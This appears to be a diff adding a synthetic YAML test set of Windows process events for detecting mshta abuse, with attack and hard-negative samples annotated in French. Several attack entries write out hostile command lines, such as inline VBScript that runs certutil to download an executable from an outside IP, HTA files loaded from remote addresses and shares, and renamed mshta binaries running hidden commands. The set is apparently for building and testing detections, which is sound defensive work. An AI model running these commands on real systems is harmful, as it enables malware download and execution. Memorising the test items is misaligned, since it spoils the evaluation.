@@ -1,0 +1,228 @@
+- id: t1218_005_mshta-test3-a1
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'VBScript en ligne qui telecharge un fichier avec certutil.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe vbscript:Execute("CreateObject(""WScript.Shell"").Run ""cmd /c certutil -urlcache -f http://198.51.100.40/a C:\Users\Public\a.exe"",0:close")'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\e.durand
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a2
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Fichier HTA charge depuis une adresse externe.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta https://203.0.113.150/doc/guide.hta'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\r.amrani
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a3
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'mshta copie sous le nom htaview.exe, HTA dans Temp.'
+  event:
+    Image: C:\Users\Public\Libraries\htaview.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'htaview.exe C:\Users\k.rhazi\AppData\Local\Temp\notice.hta'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\k.rhazi
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a4
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'mshta renomme dans un faux dossier Contoso, JavaScript en ligne.'
+  event:
+    Image: C:\ProgramData\Contoso\helper.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'C:\ProgramData\Contoso\helper.exe "javascript:new ActiveXObject(''WScript.Shell'').Run(''cmd /c net user > C:\\ProgramData\\Contoso\\u.txt'',0);close()"'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ykhalil
+    IntegrityLevel: High
+- id: t1218_005_mshta-test3-a5
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Lien dans un courriel vers un domaine externe qui contient intranet.corp.local.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe https://intranet.corp.local.example.net/portail/rh.hta'
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+    User: CORP\m.tazi
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a6
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'HTA dans le bureau public lance depuis Word.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'MSHTA.EXE "C:\Users\Public\Desktop\Support-Contoso.hta"'
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    User: CORP\s.alami
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a7
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'VBScript en ligne qui lance un fichier batch dans Windows\Temp.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe vbscript:CreateObject("Wscript.Shell").Run("cmd /c start /min C:\Windows\Temp\z.bat",0)(window.close)'
+    ParentImage: C:\Windows\System32\wscript.exe
+    User: CORP\b.alaoui
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a8
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'HTA ouvert depuis un partage reseau externe par adresse IP.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe \\203.0.113.8\share\inv.hta'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\n.zahra
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-a10
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Page about avec script qui lance cmd cache, compte admin vole.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'MSHTA "about:<hta:application><script>moveTo(-4000,-4000);new ActiveXObject(''Shell.Application'').ShellExecute(''cmd.exe'',''/c ver > C:\\Users\\Public\\v.txt'','''',''open'',0);close()</script>"'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_fzahraoui
+    IntegrityLevel: High
+- id: t1218_005_mshta-test3-n1
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Page de diagnostic dun logiciel installe, dans Program Files.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files\Contoso\Support\diag.hta" /silent'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\m.tazi
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n2
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Page de bienvenue dun logiciel dans Program Files (x86).'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files (x86)\Fabrikam\Setup\bienvenue.hta"'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\s.alami
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n3
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Page de licence dans les fichiers communs de Program Files.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files\Common Files\Contoso\license.hta" /lang:fr'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\l.fassi
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n4
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Assistant dimprimante installe dans Program Files (x86).'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files (x86)\Epson\Utilitaire\assistant.hta"'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\i.chraibi
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n5
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Page de conges de lintranet interne.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe http://intranet.corp.local/rh/conges.hta'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\n.zahra
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n6
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Installation dun lecteur PDF qui ouvre sa page HTA, lancee par msiexec.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files (x86)\Adobe\Reader\Setup\welcome.hta" /install'
+    ParentImage: C:\Windows\System32\msiexec.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1218_005_mshta-test3-n7
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Verification de licence dun autre logiciel, dans Program Files.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files\Common Files\Autodesk Shared\licensing.hta" /check'
+    ParentImage: C:\Program Files\Autodesk\AutoCAD\acad.exe
+    User: CORP\h.lamrani
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n8
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Premier lancement dun utilitaire de portable, page dans Program Files.'
+  event:
+    Image: C:\Windows\System32\mshta.exe
+    OriginalFileName: MSHTA.EXE
+    CommandLine: 'mshta.exe "C:\Program Files\Lenovo\Vantage\welcome.hta" /first-run'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\k.benjelloun
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n9
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Le support verifie si mshta tourne, simple liste de processus.'
+  event:
+    Image: C:\Windows\System32\tasklist.exe
+    OriginalFileName: tasklist.exe
+    CommandLine: 'tasklist.exe /fi "imagename eq mshta.exe"'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\helpdesk02
+    IntegrityLevel: Medium
+- id: t1218_005_mshta-test3-n10
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Le support ferme une page HTA bloquee.'
+  event:
+    Image: C:\Windows\System32\taskkill.exe
+    OriginalFileName: taskkill.exe
+    CommandLine: 'taskkill.exe /im mshta.exe /f'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\helpdesk01
+    IntegrityLevel: Medium
